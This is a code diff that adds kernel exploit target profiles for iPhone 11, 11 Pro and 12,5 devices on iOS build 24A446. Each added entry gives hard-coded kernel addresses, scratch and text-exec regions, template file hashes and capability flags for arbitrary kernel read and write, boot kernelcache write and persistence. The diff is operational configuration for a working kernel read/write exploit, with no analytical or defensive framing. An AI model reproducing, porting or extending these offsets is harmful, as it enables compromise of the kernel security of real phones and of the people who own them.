@@ -142,6 +142,167 @@ static const KRWTargetProfile kProfiles[] = {
         .zeroMapCount = 2,
     },
     {
+        // iPhone 11 (iPhone12,1) / 24A446 — own kernelcache a1918ee9...
+        // A13 H12 geometry; RemoteCall from the A14-reference draft for PID
+        // hash/thread fields plus A13 24B156 allproc.
+        .identifier = "iphone12,1-24A446",
+        .machine = "iPhone12,1",
+        .build = "24A446",
+        .capabilities = KRWCapabilityBootKCRead |
+            KRWCapabilityBootKCWrite |
+            KRWCapabilityUnalignedBufferIO |
+            KRWCapabilityExactRelayRestore |
+            KRWCapabilityTransientZeroWrite |
+            KRWCapabilityArbitraryMappedRead |
+            KRWCapabilityArbitraryMappedWrite |
+            KRWCapabilityCrossQwordIO |
+            KRWCapabilityCrossPageIO |
+            KRWCapabilityNeighborPreserving |
+            KRWCapabilityPersistentLifecycle,
+        .staticKernelBase = 0xfffffff00700c000ULL,
+        .imageSize = 0x3fa8000ULL,
+        .traceRingBase = 0xfffffff00af72680ULL,
+        .traceRingCounter = 0xfffffff00af8a680ULL,
+        .scratchBase = 0xfffffff00ad5d000ULL,
+        .scratchSize = 0x3000ULL,
+        .textExecBase = 0xfffffff00a168000ULL,
+        .textExecProbeSize = 0x100000ULL,
+        .hostVMInfo64ControlBase = 0xfffffff00ac900f0ULL,
+        .hostVMInfo64DataBase = 0xfffffff00ad1d650ULL,
+        .hostVMInfo64Size = 0x1a0,
+        .bulkReadControlBase = 0xfffffff00ac901e0ULL,
+        .bulkReadDataBase = 0xfffffff00ad1d8ecULL,
+        .bulkReadFlavor = 3,
+        .bulkReadCount = 4,
+        .bulkReadAckControlBase = 0xfffffff00ac90118ULL,
+        .bulkReadAckDataBase = 0xfffffff00ad1d7f0ULL,
+        .bulkReadAckFlavor = 5,
+        .bulkReadAckCount = 12,
+        .readPostObjectLinkOffset = 0,
+        .readSinkLowPlane = 235,
+        .readSinkHighPlane = 236,
+        .hwxCPUSubtype = 3,
+        .readTemplate = "read_h12_template",
+        .readTemplateSize = 65536,
+        .readTemplateSHA256 =
+            "d877368e572f5f2fb95f4a4597ad199b2cae84e4f7d574418e3272fc045bd20b",
+        .writeTemplate = "write_max_template",
+        .writeTemplateSize = 81920,
+        .writeTemplateSHA256 =
+            "e42142a4703dc6f575eda8ce3b3044a77a4b35b51b22a731455c3585d188e280",
+        .zeroTemplate = "zero_h12_template",
+        .zeroTemplateSize = 65536,
+        .zeroTemplateSHA256 =
+            "d877368e572f5f2fb95f4a4597ad199b2cae84e4f7d574418e3272fc045bd20b",
+        .zeroMapCount = 1,
+    },
+    {
+        // iPhone 11 Pro (iPhone12,3) / 24A446 — shares the 11 Pro Max
+        // kernelcache f5366830...
+        .identifier = "iphone12,3-24A446",
+        .machine = "iPhone12,3",
+        .build = "24A446",
+        .capabilities = KRWCapabilityBootKCRead |
+            KRWCapabilityBootKCWrite |
+            KRWCapabilityUnalignedBufferIO |
+            KRWCapabilityExactRelayRestore |
+            KRWCapabilityTransientZeroWrite |
+            KRWCapabilityArbitraryMappedRead |
+            KRWCapabilityArbitraryMappedWrite |
+            KRWCapabilityCrossQwordIO |
+            KRWCapabilityCrossPageIO |
+            KRWCapabilityNeighborPreserving |
+            KRWCapabilityPersistentLifecycle,
+        .staticKernelBase = 0xfffffff00700c000ULL,
+        .imageSize = 0x3fb4000ULL,
+        .traceRingBase = 0xfffffff00af7ea00ULL,
+        .traceRingCounter = 0xfffffff00af96a00ULL,
+        .scratchBase = 0xfffffff00ad69000ULL,
+        .scratchSize = 0x3000ULL,
+        .textExecBase = 0xfffffff00a174000ULL,
+        .textExecProbeSize = 0x100000ULL,
+        .hostVMInfo64ControlBase = 0xfffffff00ac9c0f0ULL,
+        .hostVMInfo64DataBase = 0xfffffff00ad29650ULL,
+        .hostVMInfo64Size = 0x1a0,
+        .bulkReadControlBase = 0xfffffff00ac9c1e0ULL,
+        .bulkReadDataBase = 0xfffffff00ad298ecULL,
+        .bulkReadFlavor = 3,
+        .bulkReadCount = 4,
+        .bulkReadAckControlBase = 0xfffffff00ac9c118ULL,
+        .bulkReadAckDataBase = 0xfffffff00ad297f0ULL,
+        .bulkReadAckFlavor = 5,
+        .bulkReadAckCount = 12,
+        .readPostObjectLinkOffset = 0,
+        .readSinkLowPlane = 235,
+        .readSinkHighPlane = 236,
+        .hwxCPUSubtype = 3,
+        .readTemplate = "read_h12_template",
+        .readTemplateSize = 65536,
+        .readTemplateSHA256 =
+            "d877368e572f5f2fb95f4a4597ad199b2cae84e4f7d574418e3272fc045bd20b",
+        .writeTemplate = "write_max_template",
+        .writeTemplateSize = 81920,
+        .writeTemplateSHA256 =
+            "e42142a4703dc6f575eda8ce3b3044a77a4b35b51b22a731455c3585d188e280",
+        .zeroTemplate = "zero_h12_template",
+        .zeroTemplateSize = 65536,
+        .zeroTemplateSHA256 =
+            "d877368e572f5f2fb95f4a4597ad199b2cae84e4f7d574418e3272fc045bd20b",
+        .zeroMapCount = 1,
+    },
+    {
+        .identifier = "iphone12,5-24A446",
+        .machine = "iPhone12,5",
+        .build = "24A446",
+        .capabilities = KRWCapabilityBootKCRead |
+            KRWCapabilityBootKCWrite |
+            KRWCapabilityUnalignedBufferIO |
+            KRWCapabilityExactRelayRestore |
+            KRWCapabilityTransientZeroWrite |
+            KRWCapabilityArbitraryMappedRead |
+            KRWCapabilityArbitraryMappedWrite |
+            KRWCapabilityCrossQwordIO |
+            KRWCapabilityCrossPageIO |
+            KRWCapabilityNeighborPreserving |
+            KRWCapabilityPersistentLifecycle,
+        .staticKernelBase = 0xfffffff00700c000ULL,
+        .imageSize = 0x3fb4000ULL,
+        .traceRingBase = 0xfffffff00af7ea00ULL,
+        .traceRingCounter = 0xfffffff00af96a00ULL,
+        .scratchBase = 0xfffffff00ad69000ULL,
+        .scratchSize = 0x3000ULL,
+        .textExecBase = 0xfffffff00a174000ULL,
+        .textExecProbeSize = 0x100000ULL,
+        .hostVMInfo64ControlBase = 0xfffffff00ac9c0f0ULL,
+        .hostVMInfo64DataBase = 0xfffffff00ad29650ULL,
+        .hostVMInfo64Size = 0x1a0,
+        .bulkReadControlBase = 0xfffffff00ac9c1e0ULL,
+        .bulkReadDataBase = 0xfffffff00ad298ecULL,
+        .bulkReadFlavor = 3,
+        .bulkReadCount = 4,
+        .bulkReadAckControlBase = 0xfffffff00ac9c118ULL,
+        .bulkReadAckDataBase = 0xfffffff00ad297f0ULL,
+        .bulkReadAckFlavor = 5,
+        .bulkReadAckCount = 12,
+        .readPostObjectLinkOffset = 0,
+        .readSinkLowPlane = 235,
+        .readSinkHighPlane = 236,
+        .hwxCPUSubtype = 3,
+        .readTemplate = "read_h12_template",
+        .readTemplateSize = 65536,
+        .readTemplateSHA256 =
+            "d877368e572f5f2fb95f4a4597ad199b2cae84e4f7d574418e3272fc045bd20b",
+        .writeTemplate = "write_max_template",
+        .writeTemplateSize = 81920,
+        .writeTemplateSHA256 =
+            "e42142a4703dc6f575eda8ce3b3044a77a4b35b51b22a731455c3585d188e280",
+        .zeroTemplate = "zero_h12_template",
+        .zeroTemplateSize = 65536,
+        .zeroTemplateSHA256 =
+            "d877368e572f5f2fb95f4a4597ad199b2cae84e4f7d574418e3272fc045bd20b",
+        .zeroMapCount = 1,
+    },
+    {
         .identifier = "iphone12,1-24B156",
         .machine = "iPhone12,1",
         .build = "24B156",
